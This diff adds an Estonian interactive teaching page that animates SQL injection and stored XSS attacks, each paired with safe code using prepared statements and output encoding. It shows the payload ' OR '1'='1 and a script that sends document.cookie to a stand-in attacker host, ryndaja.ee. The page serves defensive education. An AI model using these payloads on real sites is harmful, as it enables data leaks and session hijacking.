@@ -1,0 +1,381 @@
+<!DOCTYPE html>
+<html lang="et">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SQL-süst ja XSS – animatsioon samm-sammult</title>
+<style>
+:root{--bg:#fff;--card:#f6f5f1;--text:#1f1f1d;--muted:#6b6a65;--border:#d6d4cc;--accent-bg:#e6f1fb;--accent:#0c447c;
+--ok-bg:#e7f1d9;--ok:#3b6d11;--bad-bg:#fcebeb;--bad:#a32d2d;--bad-line:#e24b4a;--warn-bg:#fbf0d8;--warn:#8a5a00;
+--data-bg:#e1f5ee;--data:#085041;--mono:ui-monospace,SFMono-Regular,Consolas,"Liberation Mono",monospace}
+@media (prefers-color-scheme:dark){:root{--bg:#1c1c1b;--card:#262624;--text:#ecebe6;--muted:#a3a29c;--border:#44443f;
+--accent-bg:#0c447c;--accent:#b5d4f4;--ok-bg:#2b3d16;--ok:#a7d173;--bad-bg:#50201f;--bad:#f09595;--bad-line:#e24b4a;--warn-bg:#4a3a12;--warn:#e8c879;--data-bg:#085041;--data:#9fe1cb}}
+*{box-sizing:border-box}
+body{font-family:system-ui,-apple-system,"Segoe UI",sans-serif;background:var(--bg);color:var(--text);max-width:860px;margin:2rem auto;padding:0 1rem;line-height:1.6}
+h1{font-size:24px;font-weight:600}
+nav{font-size:14px}nav a{color:var(--accent);text-decoration:none;margin-right:14px}nav a:hover{text-decoration:underline}
+.lead{color:var(--muted);font-size:15px}
+.tabs{display:flex;gap:8px;margin:1.2rem 0 .3rem;flex-wrap:wrap}
+.tabs button{font-size:15px;padding:8px 16px;border:1px solid var(--border);border-radius:10px 10px 0 0;background:var(--card);color:var(--muted);cursor:pointer;font-family:inherit}
+.tabs button.on{background:var(--bg);color:var(--text);border-bottom-color:var(--bg);font-weight:600}
+.variant{display:flex;gap:8px;align-items:center;margin:.6rem 0}
+.variant .seg{display:inline-flex;border:1px solid var(--border);border-radius:9px;overflow:hidden}
+.variant .seg button{font-size:13.5px;padding:6px 14px;border:0;background:var(--bg);color:var(--muted);cursor:pointer;font-family:inherit}
+.variant .seg button.on{color:#fff}
+.variant .seg button.on.danger{background:var(--bad)}
+.variant .seg button.on.safe{background:var(--ok)}
+/* stage */
+.stage{position:relative;background:var(--card);border:1px solid var(--border);border-radius:14px;padding:1.1rem;margin:.4rem 0 0}
+.nodes{display:flex;gap:10px;justify-content:space-between;flex-wrap:wrap}
+.node{flex:1 1 150px;min-width:140px;background:var(--bg);border:1.5px solid var(--border);border-radius:12px;padding:.6rem .7rem;transition:border-color .25s,box-shadow .25s,transform .25s}
+.node .nhead{font-size:14px;font-weight:600;display:flex;align-items:center;gap:6px}
+.node .nsub{font-size:12px;color:var(--muted);margin-top:2px}
+.node .nstat{font-size:12.5px;margin-top:8px;min-height:34px;font-family:var(--mono);line-height:1.5;word-break:break-word}
+.node.focus{border-color:var(--accent);box-shadow:0 0 0 3px var(--accent-bg)}
+.node.danger{border-color:var(--bad);box-shadow:0 0 0 3px var(--bad-bg)}
+.node.safe{border-color:var(--ok);box-shadow:0 0 0 3px var(--ok-bg)}
+.node .screen{margin-top:8px;background:#fff;color:#111;border:1px solid var(--border);border-radius:7px;padding:6px 8px;font-size:12px;min-height:30px}
+@media (prefers-color-scheme:dark){.node .screen{background:#f3f3ef;color:#111}}
+.packet{position:absolute;left:0;top:0;transform:translate(-50%,-50%);background:var(--accent);color:#fff;font-family:var(--mono);font-size:12px;padding:4px 9px;border-radius:7px;box-shadow:0 3px 10px rgba(0,0,0,.25);transition:left .7s cubic-bezier(.5,0,.3,1),top .7s cubic-bezier(.5,0,.3,1),opacity .25s,background .25s;max-width:260px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;pointer-events:none;z-index:5}
+.packet.danger{background:var(--bad)}
+.packet.hide{opacity:0}
+/* narration */
+.narr{border:1px solid var(--border);border-top:0;border-radius:0 0 14px 14px;background:var(--bg);padding:1rem 1.1rem}
+.narr .step{font-size:12.5px;color:var(--muted);text-transform:uppercase;letter-spacing:.04em}
+.narr .title{font-size:16.5px;font-weight:600;margin:.15rem 0 .35rem}
+.narr .text{font-size:15px}
+.codebox{font-family:var(--mono);font-size:13px;background:var(--card);border:1px solid var(--border);border-radius:8px;padding:.5rem .7rem;margin:.6rem 0 0;white-space:pre-wrap;word-break:break-word;line-height:1.7}
+.codebox .k{color:var(--bad);font-weight:600}
+.codebox .d{background:var(--data-bg);color:var(--data);border-radius:3px;padding:0 3px}
+.logs{display:flex;gap:10px;flex-wrap:wrap;margin-top:.7rem}
+.logbox{flex:1 1 220px;background:#0d1117;color:#8be9fd;border-radius:8px;padding:.5rem .7rem;font-family:var(--mono);font-size:12px;min-height:58px;line-height:1.7;overflow-x:auto}
+.logbox .lhead{color:#6b7684;font-size:11px;text-transform:uppercase;letter-spacing:.04em;margin-bottom:3px}
+.logbox .atk{color:#f09595}
+.logbox .warnln{color:#e8c879}
+.verdict{font-size:14.5px;border-radius:8px;padding:.55rem .8rem;margin-top:.7rem;font-weight:500}
+.verdict.danger{background:var(--bad-bg);color:var(--bad)}
+.verdict.safe{background:var(--ok-bg);color:var(--ok)}
+.controls{display:flex;gap:8px;align-items:center;margin-top:.9rem;flex-wrap:wrap}
+.controls button{font-size:14px;padding:7px 12px;border:1px solid var(--border);border-radius:9px;background:var(--bg);color:var(--text);cursor:pointer;font-family:inherit}
+.controls button:hover{background:var(--card)}
+.controls button:disabled{opacity:.4;cursor:default}
+.controls .play{background:var(--accent);color:#fff;border-color:var(--accent)}
+.progress{flex:1;min-width:120px;height:6px;background:var(--border);border-radius:3px;overflow:hidden}
+.progress>div{height:100%;background:var(--accent);width:0;transition:width .3s}
+.spd{font-size:13px;color:var(--muted)}
+.intro{font-size:15px}
+h2{font-size:19px;font-weight:600;margin-top:2.2rem}
+footer{margin-top:3rem;padding-top:1.3rem;border-top:1px solid var(--border);font-size:13px;color:var(--muted)}
+</style>
+</head>
+<body>
+<h1>SQL-süst ja XSS – animatsioon samm-sammult</h1>
+<nav>
+  <a href="https://github.com/valdonolvak/Operatsioonis-steemi-ja-k-berturbe-alused/blob/main/peatykid/24-kuberturbe-pohimoisted.md">← Peatükk 24</a>
+  <a href="https://valdonolvak.github.io/Operatsioonis-steemi-ja-k-berturbe-alused/interaktiivne/24-sql-syst-ja-xss.html">Proovi ise (sisend)</a>
+</nav>
+<p class="lead">Vaata, mis <b>päriselt juhtub</b>, kui rünne kulgeb: kuhu andmed liiguvad, mida server teeb, mida andmebaas tagastab, mis jääb <b>serveri logisse</b> ja — XSS-i puhul — mis juhtub <b>ohvri arvutis</b> ja <b>ründaja serveris</b>. Võrdle ohtlikku ja turvalist koodi. Ükski skript siin päriselt ei käivitu.</p>
+
+<div class="tabs">
+  <button id="tab-sql" class="on">① SQL-süst</button>
+  <button id="tab-xss">② XSS</button>
+</div>
+
+<div class="variant">
+  <span class="spd">Kood:</span>
+  <span class="seg">
+    <button id="var-bad" class="on danger">Ohtlik</button>
+    <button id="var-safe" class="safe">Turvaline</button>
+  </span>
+  <span class="spd" id="scene-name"></span>
+</div>
+
+<div class="stage" id="stage">
+  <div class="nodes" id="nodes"></div>
+  <div class="packet hide" id="packet"></div>
+</div>
+<div class="narr">
+  <div class="step" id="n-step"></div>
+  <div class="title" id="n-title"></div>
+  <div class="text" id="n-text"></div>
+  <div class="codebox" id="n-code" style="display:none"></div>
+  <div class="logs" id="n-logs"></div>
+  <div class="verdict" id="n-verdict" style="display:none"></div>
+  <div class="controls">
+    <button id="c-restart" title="Algusesse">↻</button>
+    <button id="c-prev" title="Eelmine">◀</button>
+    <button id="c-play" class="play" title="Esita / paus">▶ Esita</button>
+    <button id="c-next" title="Järgmine">▶</button>
+    <div class="progress"><div id="c-prog"></div></div>
+    <span class="spd">kiirus <select id="c-speed" style="font-family:inherit"><option value="3200">aeglane</option><option value="2200" selected>tavaline</option><option value="1300">kiire</option></select></span>
+  </div>
+</div>
+
+<footer>
+Õppematerjal peatükile 24. Rünnakuid tohib harjutada ainult oma masinas või isoleeritud laboris.
+Interaktiivne sisendi-näide: <a href="https://valdonolvak.github.io/Operatsioonis-steemi-ja-k-berturbe-alused/interaktiivne/24-sql-syst-ja-xss.html">24-sql-syst-ja-xss.html</a>.
+Tagasi: <a href="https://github.com/valdonolvak/Operatsioonis-steemi-ja-k-berturbe-alused/blob/main/peatykid/24-kuberturbe-pohimoisted.md">peatükk 24</a>.
+</footer>
+
+<script>
+"use strict";
+const $=(s,r=document)=>r.querySelector(s);
+const E=(t,c,h)=>{const e=document.createElement(t);if(c)e.className=c;if(h!=null)e.innerHTML=h;return e;};
+
+/* ---------- Stseenide definitsioon ---------- */
+// node: {id,icon,head,sub}
+// step: {focus:[id], danger:[id], safe:[id], from,to, pkt, pktDanger, title, text,
+//        code, stat:{id,html}, screen:{id,html}, log:{id,line,cls}, clearLogs, verdict:{cls,html}}
+const SCENES={
+sql:{
+  name:'otsing.php?nimi=…',
+  logs:[{id:'srv',head:'Serveri logi (access.log)'}],
+  nodes:[
+    {id:'att',icon:'🧑‍💻',head:'Ründaja brauser',sub:'sisestab aadressi'},
+    {id:'srv',icon:'🖥️',head:'Veebiserver (PHP)',sub:'ehitab päringu'},
+    {id:'db',icon:'🗄️',head:'Andmebaas',sub:'täidab päringu'}
+  ],
+  bad:[
+    {focus:['att'],title:'1. Ründaja kirjutab payloadi',
+     text:'Otsinguväli võtab nime aadressiribalt. Tavalise nime asemel kirjutab ründaja ülakoma ja loogikatüki.',
+     stat:{id:'att',html:"nimi = <b>' OR '1'='1</b>"},
+     code:"otsing.php?nimi=<k>' OR '1'='1</k>"},
+    {from:'att',to:'srv',pkt:"nimi=' OR '1'='1",pktDanger:true,focus:['srv'],
+     title:'2. Päring jõuab serverisse',
+     text:'Brauser saadab HTTP-päringu. Sisend on praegu veel lihtsalt tekst — oht tekib alles serveris.',
+     log:{id:'srv',line:"GET /otsing.php?nimi=' OR '1'='1"}},
+    {danger:['srv'],title:'3. Server kleebib sisendi päringusse',
+     text:'Ohtlik kood liidab sisendi otse SQL-stringi. PHP ei tunne SQL-i — ta ei tea, kus programmeerija tekst lõpeb ja kasutaja oma algab. Ülakoma sulgeb stringi ja OR \'1\'=\'1\' teeb tingimuse alati tõeseks.',
+     code:'$sql = "SELECT * FROM users WHERE name = \'" . $_GET[\'nimi\'] . "\'";\n→  SELECT * FROM users WHERE name = \'<k>\' OR \'1\'=\'1</k>\'',
+     stat:{id:'srv',html:"WHERE name=''<br>&nbsp;&nbsp;<b>OR '1'='1'</b>"}},
+    {from:'srv',to:'db',pkt:"SELECT … OR '1'='1'",pktDanger:true,focus:['db'],
+     title:'4. Server saadab päringu andmebaasile',
+     text:'Andmebaas saab ühe valmis teksti. Ta ei tea, et osa sellest tuli kasutajalt — ta lihtsalt täidab käsu.'},
+    {danger:['db'],title:'5. Tingimus on alati tõene',
+     text:"'1'='1' on alati tõene, seega WHERE sobib IGA reaga. Päring tagastab kõik kasutajad, mitte ainult otsitava.",
+     stat:{id:'db',html:'tagastab <b>KÕIK</b> read:<br>mari, jaan, <b>admin</b>…'}},
+    {from:'db',to:'srv',pkt:'3 rida (mari, jaan, admin)',pktDanger:true,focus:['srv'],
+     title:'6. Andmebaas tagastab kõik read',
+     text:'Andmebaas saadab kõik kasutajad tagasi serverile. Loogika poolest on kõik korras — viga oli päringu ehitamises.',
+     log:{id:'srv',line:'200 OK – tagastatud 3 rida',cls:'warnln'}},
+    {from:'srv',to:'att',pkt:'HTML: kõik kasutajad',pktDanger:true,focus:['att'],
+     title:'7. Server saadab lehe brauserisse',
+     text:'Ründaja näeb nüüd kõigi kasutajate andmeid, kuigi tal pole selleks mingit õigust.',
+     screen:{id:'att',html:'👤 mari<br>👤 jaan<br>👤 <b>admin</b> — leke!'}},
+    {danger:['att'],title:'8. Tulemus: andmeleke',
+     text:'Üks ülakoma sisendis muutis andmebaasi tulemuse. Sisselogimisvormis tähendab sama trikk sageli sisselogimist ilma paroolita.',
+     verdict:{cls:'danger',html:'💥 <b>Rünnak õnnestus.</b> Sisend muutus käsu osaks ja lekitas kõik kasutajad. Serveri logis paistab ülakoma päringus — tuvastamise vihje.'}}
+  ],
+  safe:[
+    {focus:['att'],title:'1. Sama payload, turvaline kood',
+     text:'Ründaja kirjutab täpselt sama sisendi. Vaatame, miks parameetritega päring selle kahjutuks teeb.',
+     stat:{id:'att',html:"nimi = <b>' OR '1'='1</b>"},
+     code:"otsing.php?nimi=<k>' OR '1'='1</k>"},
+    {from:'att',to:'srv',pkt:"nimi=' OR '1'='1",focus:['srv'],
+     title:'2. Päring jõuab serverisse',
+     text:'Sama HTTP-päring kui enne.',
+     log:{id:'srv',line:"GET /otsing.php?nimi=' OR '1'='1"}},
+    {safe:['srv'],title:'3. Server kasutab parameetritega päringut',
+     text:'Turvaline kood saadab andmebaasile kõigepealt päringu STRUKTUURI kohahoidjaga ? ja alles siis väärtuse — eraldi. Käsu kuju on lukus, enne kui andmebaas väärtust näeb.',
+     code:'$stmt = $pdo->prepare("SELECT * FROM users WHERE name = <d>?</d>");\n$stmt->execute([$_GET[\'nimi\']]);',
+     stat:{id:'srv',html:'struktuur: … name = <b>?</b><br>väärtus: eraldi'}},
+    {from:'srv',to:'db',pkt:'struktuur  +  väärtus (eraldi)',focus:['db'],
+     title:'4. Struktuur ja väärtus liiguvad eraldi',
+     text:'Andmebaas parsib päringu kuju ENNE, kui näeb väärtust. Väärtus pannakse ? kohale andmena ja seda ei tõlgendata kunagi käsuna.'},
+    {safe:['db'],title:'5. Väärtust otsitakse nimena',
+     text:"Andmebaas otsib kasutajat, kelle nimi on TÄPSELT ' OR '1'='1 (koos ülakomade ja kõigega). Sellist kasutajat pole.",
+     stat:{id:'db',html:"otsib nime<br>\"' OR '1'='1\"<br><b>0 rida</b>"}},
+    {from:'db',to:'srv',pkt:'0 rida',focus:['srv'],
+     title:'6. Andmebaas tagastab tühja tulemuse',
+     text:'Ükski rida ei sobinud. Sisend jäi andmeks ega saanud käsku muuta.',
+     log:{id:'srv',line:'200 OK – tagastatud 0 rida'}},
+    {from:'srv',to:'att',pkt:'HTML: kasutajat ei leitud',focus:['att'],
+     title:'7. Leht: kasutajat ei leitud',
+     text:'Ründaja näeb ainult „kasutajat ei leitud“. Aus nimi, nt O’Brien, leitakse endiselt õigesti.',
+     screen:{id:'att',html:'Kasutajat ei leitud.'}},
+    {safe:['att'],title:'8. Tulemus: rünnak nurjus',
+     text:'Põhimõte: sisend jääb alati ANDMEKS, olgu selles mis tahes märgid. Sama ideed kasutab XSS-i vastu väljundi kodeerimine.',
+     verdict:{cls:'safe',html:'✅ <b>Rünnak nurjus.</b> Parameetritega päring hoiab käsu ja andmed eraldi. Ülakomade „puhastamine“ ei ole lahendus — parameetrid on.'}}
+  ]
+},
+xss:{
+  name:'kommentaar lehel',
+  logs:[{id:'alog',head:'Ründaja serveri logi (ryndaja.ee)'}],
+  nodes:[
+    {id:'att',icon:'🦹',head:'Ründaja',sub:'kirjutab kommentaari'},
+    {id:'srv',icon:'🖥️',head:'Server + andmebaas',sub:'salvestab kommentaari'},
+    {id:'vic',icon:'🧑',head:'Ohvri brauser',sub:'avab lehe hiljem'},
+    {id:'atk',icon:'🖥️',head:'Ründaja server',sub:'ryndaja.ee'}
+  ],
+  bad:[
+    {focus:['att'],title:'1. Ründaja kirjutab „kommentaari“',
+     text:'Kommentaariväli ootab teksti. Ründaja kirjutab sinna hoopis skripti, mis saadab lugeja küpsise tema serverisse.',
+     stat:{id:'att',html:'&lt;script&gt;fetch(<br>\'ryndaja.ee/?c=\'+<br>document.cookie)&lt;/script&gt;'},
+     code:"kommentaar = <k>&lt;script&gt;fetch('https://ryndaja.ee/?c='+document.cookie)&lt;/script&gt;</k>"},
+    {from:'att',to:'srv',pkt:'<script>…cookie…<\/script>',pktDanger:true,focus:['srv'],
+     title:'2. Kommentaar salvestatakse',
+     text:'Ohtlik leht salvestab kommentaari andmebaasi MUUTMATA kujul. See on „salvestatud XSS“ — püünis ootab järgmisi külastajaid.',
+     stat:{id:'srv',html:'DB: kommentaar<br>salvestatud<br>muutmata'}},
+    {focus:['vic'],title:'3. Hiljem avab ohver lehe',
+     text:'Tavaline kasutaja avab kommentaaride lehe. Server paneb salvestatud kommentaari lehele nii, nagu see on.',
+     code:'echo "&lt;p&gt;" . $kommentaar . "&lt;/p&gt;";\n→  &lt;p&gt;<k>&lt;script&gt;…&lt;/script&gt;</k>&lt;/p&gt;'},
+    {from:'srv',to:'vic',pkt:'<p><script>…<\/script></p>',pktDanger:true,focus:['vic'],
+     title:'4. Leht jõuab ohvri brauserisse',
+     text:'Server saadab HTML-i, mille sees on ründaja skript. Brauser ei tea, et osa HTML-ist tuli ründajalt.'},
+    {danger:['vic'],title:'5. Skript käivitub OHVRI arvutis',
+     text:'HTML-is tähistab märk &lt; sildi algust. Brauser loeb &lt;script&gt; sildina ja KÄIVITAB selle — ohvri brauseris, lehe nimel. Nüüd pääseb skript ligi ohvri küpsistele.',
+     stat:{id:'vic',html:'brauser käivitab<br><b>&lt;script&gt;</b><br>loeb document.cookie'},
+     screen:{id:'vic',html:'Kommentaarid:<br>(skript töötab vaikselt taustal)'}},
+    {from:'vic',to:'atk',pkt:'GET /?c=session=abc123',pktDanger:true,focus:['atk'],
+     title:'6. Küpsis saadetakse ründaja serverisse',
+     text:'Skript saadab ohvri seansiküpsise ründaja serverisse ryndaja.ee. Ohver ei märka midagi.',
+     log:{id:'alog',line:'GET /?c=session=abc123  ← ohvri küpsis',cls:'atk'}},
+    {danger:['atk'],title:'7. Ründaja saab ohvri seansi',
+     text:'Seansiküpsisega logib ründaja ohvri kontosse ILMA parooli ja MFA-ta, sest ohver oli juba sisse loginud.',
+     verdict:{cls:'danger',html:'💥 <b>Rünnak õnnestus.</b> Sisend muutus brauseri jaoks koodiks. Salvestatud XSS tabab iga lehe lugejat. Sõna „script“ pole vajagi — ka &lt;img src=x onerror=…&gt; käivitaks skripti.'}}
+  ],
+  safe:[
+    {focus:['att'],title:'1. Sama „kommentaar“, turvaline kood',
+     text:'Ründaja kirjutab täpselt sama skripti. Vaatame, miks väljundi kodeerimine selle kahjutuks teeb.',
+     stat:{id:'att',html:'&lt;script&gt;fetch(<br>\'ryndaja.ee/?c=\'+<br>document.cookie)&lt;/script&gt;'},
+     code:"kommentaar = <k>&lt;script&gt;…document.cookie…&lt;/script&gt;</k>"},
+    {from:'att',to:'srv',pkt:'<script>…cookie…<\/script>',focus:['srv'],
+     title:'2. Kommentaar salvestatakse',
+     text:'Algne tekst salvestatakse andmebaasi nagu ikka. Kaitse ei toimu salvestamisel, vaid VÄLJASTAMISEL.',
+     stat:{id:'srv',html:'DB: algtekst<br>salvestatud'}},
+    {safe:['srv'],title:'3. Server kodeerib väljundi',
+     text:'Turvaline kood jooksutab kommentaari enne HTML-i panemist läbi htmlspecialchars(). Erimärgid < > " muudetakse HTML-olemiteks: &lt; &gt;.',
+     code:'echo "&lt;p&gt;" . htmlspecialchars($kommentaar) . "&lt;/p&gt;";\n→  &lt;p&gt;<d>&amp;lt;script&amp;gt;…&amp;lt;/script&amp;gt;</d>&lt;/p&gt;',
+     stat:{id:'srv',html:'&lt; → &amp;lt;<br>&gt; → &amp;gt;'}},
+    {from:'srv',to:'vic',pkt:'&lt;p&gt;&amp;lt;script&amp;gt;…',focus:['vic'],
+     title:'4. Leht jõuab ohvri brauserisse',
+     text:'Brauser saab teksti, kus < on kirjutatud kujul &lt;. See EI ole enam sildi algus, vaid lihtsalt kuvatav märk.'},
+    {safe:['vic'],title:'5. Brauser näitab teksti, ei käivita',
+     text:'Brauser näeb &lt;script&gt; ja joonistab ekraanile märgid &lt;script&gt;…&lt;/script&gt; kui tavalise teksti. Midagi ei käivitu.',
+     stat:{id:'vic',html:'kuvab TEKSTINA:<br>&lt;script&gt;…<br>ei käivita'},
+     screen:{id:'vic',html:'Kommentaarid:<br>&lt;script&gt;fetch(\'ryndaja.ee…\')&lt;/script&gt;'}},
+    {safe:['vic'],title:'6. Ründaja serverisse ei tule midagi',
+     text:'Kuna skript ei käivitunud, ei saadeta ühtegi küpsist. Ründaja server jääb tühjaks.',
+     log:{id:'alog',line:'(ühtegi päringut ei saabunud)'}},
+    {safe:['atk'],title:'7. Tulemus: skript jäi tekstiks',
+     text:'Põhimõte on sama mis SQL-süsti juures: sisend jääb andmeks. Lisakaitse: Content-Security-Policy päis ja küpsiste HttpOnly-lipp.',
+     verdict:{cls:'safe',html:'✅ <b>Rünnak nurjus.</b> Kodeeri VÄLJASTAMISEL (mitte salvestamisel). JavaScriptis kasuta element.textContent, mitte innerHTML.'}}
+  ]
+}
+};
+
+/* ---------- Mootor ---------- */
+let scene='sql', variant='bad', steps=[], idx=0, timer=null, nodeEls={}, logState={};
+const stage=$('#stage'), nodesWrap=$('#nodes'), packet=$('#packet');
+
+function buildScene(){
+  const sc=SCENES[scene];
+  $('#scene-name').textContent='· '+sc.name;
+  nodesWrap.innerHTML=''; nodeEls={};
+  sc.nodes.forEach(n=>{
+    const el=E('div','node');
+    el.append(E('div','nhead',`<span>${n.icon}</span>${n.head}`));
+    el.append(E('div','nsub',n.sub));
+    el.append(E('div','nstat',''));
+    if(n.id==='vic'||n.id==='att'){ /* koht ekraanile lisatakse vajadusel */ }
+    nodesWrap.append(el); nodeEls[n.id]=el;
+  });
+  steps=sc[variant];
+  idx=0; render(true);
+}
+function clearNodeStates(){
+  Object.values(nodeEls).forEach(el=>{el.classList.remove('focus','danger','safe');});
+}
+function resetDynamic(){
+  // tühjenda statused, ekraanid, logid kuni praeguse sammuni
+  Object.values(nodeEls).forEach(el=>{el.querySelector('.nstat').innerHTML='';const s=el.querySelector('.screen');if(s)s.remove();});
+  logState={};
+  renderLogs();
+}
+function renderLogs(){
+  const sc=SCENES[scene], host=$('#n-logs'); host.innerHTML='';
+  sc.logs.forEach(l=>{
+    const box=E('div','logbox'); box.append(E('div','lhead',l.head));
+    (logState[l.id]||[]).forEach(ln=>{const d=E('div',ln.cls||'',ln.line);box.append(d);});
+    host.append(box);
+  });
+}
+function centerOf(id){
+  const el=nodeEls[id]; if(!el)return{x:0,y:0};
+  const r=el.getBoundingClientRect(), s=stage.getBoundingClientRect();
+  return {x:r.left-s.left+r.width/2, y:r.top-s.top+r.height/2};
+}
+function placePacket(id,show){
+  const c=centerOf(id);
+  packet.style.left=c.x+'px'; packet.style.top=c.y+'px';
+  packet.classList.toggle('hide',!show);
+}
+function render(instant){
+  const st=steps[idx];
+  // rebuild dynamic state from step 0..idx so prev/jump works
+  resetDynamic();
+  for(let i=0;i<=idx;i++){
+    const s=steps[i];
+    if(s.stat&&nodeEls[s.stat.id]) nodeEls[s.stat.id].querySelector('.nstat').innerHTML=s.stat.html;
+    if(s.screen&&nodeEls[s.screen.id]){
+      let sc2=nodeEls[s.screen.id].querySelector('.screen');
+      if(!sc2){sc2=E('div','screen','');nodeEls[s.screen.id].append(sc2);}
+      sc2.innerHTML=s.screen.html;
+    }
+    if(s.log){ (logState[s.log.id]=logState[s.log.id]||[]).push({line:s.log.line,cls:s.log.cls}); }
+  }
+  renderLogs();
+  clearNodeStates();
+  (st.focus||[]).forEach(id=>nodeEls[id]&&nodeEls[id].classList.add('focus'));
+  (st.danger||[]).forEach(id=>nodeEls[id]&&nodeEls[id].classList.add('danger'));
+  (st.safe||[]).forEach(id=>nodeEls[id]&&nodeEls[id].classList.add('safe'));
+  // packet
+  packet.className='packet'+(st.pktDanger?' danger':'');
+  if(st.pkt){
+    packet.textContent=st.pkt;
+    if(st.from&&instant!==true){ placePacket(st.from,true); requestAnimationFrame(()=>requestAnimationFrame(()=>placePacket(st.to||st.from,true))); }
+    else placePacket(st.to||st.from||(st.focus&&st.focus[0]),true);
+  } else {
+    const anchor=(st.danger&&st.danger[0])||(st.safe&&st.safe[0])||(st.focus&&st.focus[0]);
+    if(anchor) placePacket(anchor,false); else packet.classList.add('hide');
+  }
+  // narration
+  $('#n-step').textContent=`Samm ${idx+1} / ${steps.length}`;
+  $('#n-title').textContent=st.title;
+  $('#n-text').innerHTML=st.text;
+  const code=$('#n-code');
+  if(st.code){code.style.display='';code.innerHTML=st.code;} else code.style.display='none';
+  const v=$('#n-verdict');
+  if(st.verdict){v.style.display='';v.className='verdict '+st.verdict.cls;v.innerHTML=st.verdict.html;} else v.style.display='none';
+  $('#c-prog').style.width=((idx+1)/steps.length*100)+'%';
+  $('#c-prev').disabled=idx===0;
+  $('#c-next').disabled=idx===steps.length-1;
+}
+function go(n){ idx=Math.max(0,Math.min(steps.length-1,n)); render(); }
+function next(){ if(idx<steps.length-1) go(idx+1); else stop(); }
+function play(){
+  if(timer){stop();return;}
+  if(idx===steps.length-1) go(0);
+  $('#c-play').innerHTML='⏸ Paus';
+  const sp=+$('#c-speed').value;
+  timer=setInterval(()=>{ if(idx>=steps.length-1){stop();return;} next(); }, sp);
+}
+function stop(){ if(timer){clearInterval(timer);timer=null;} $('#c-play').innerHTML='▶ Esita'; }
+
+$('#c-next').onclick=()=>{stop();next();};
+$('#c-prev').onclick=()=>{stop();go(idx-1);};
+$('#c-restart').onclick=()=>{stop();go(0);};
+$('#c-play').onclick=play;
+$('#c-speed').onchange=()=>{ if(timer){stop();play();} };
+function setTab(s){ scene=s; stop(); $('#tab-sql').classList.toggle('on',s==='sql'); $('#tab-xss').classList.toggle('on',s==='xss'); buildScene(); }
+$('#tab-sql').onclick=()=>setTab('sql');
+$('#tab-xss').onclick=()=>setTab('xss');
+function setVar(v){ variant=v; stop(); $('#var-bad').classList.toggle('on',v==='bad'); $('#var-safe').classList.toggle('on',v==='safe'); buildScene(); }
+$('#var-bad').onclick=()=>setVar('bad');
+$('#var-safe').onclick=()=>setVar('safe');
+window.addEventListener('resize',()=>{ const st=steps[idx]; if(st){ const a=st.to||st.from||(st.focus&&st.focus[0])||(st.danger&&st.danger[0])||(st.safe&&st.safe[0]); if(a) placePacket(a,!packet.classList.contains('hide')); }});
+window.addEventListener('hashchange',()=>{ if(location.hash==='#xss')setTab('xss'); else if(location.hash==='#sql')setTab('sql'); });
+if(location.hash==='#xss'){ setTab('xss'); } else { buildScene(); }
+</script>
+</body>
+</html>
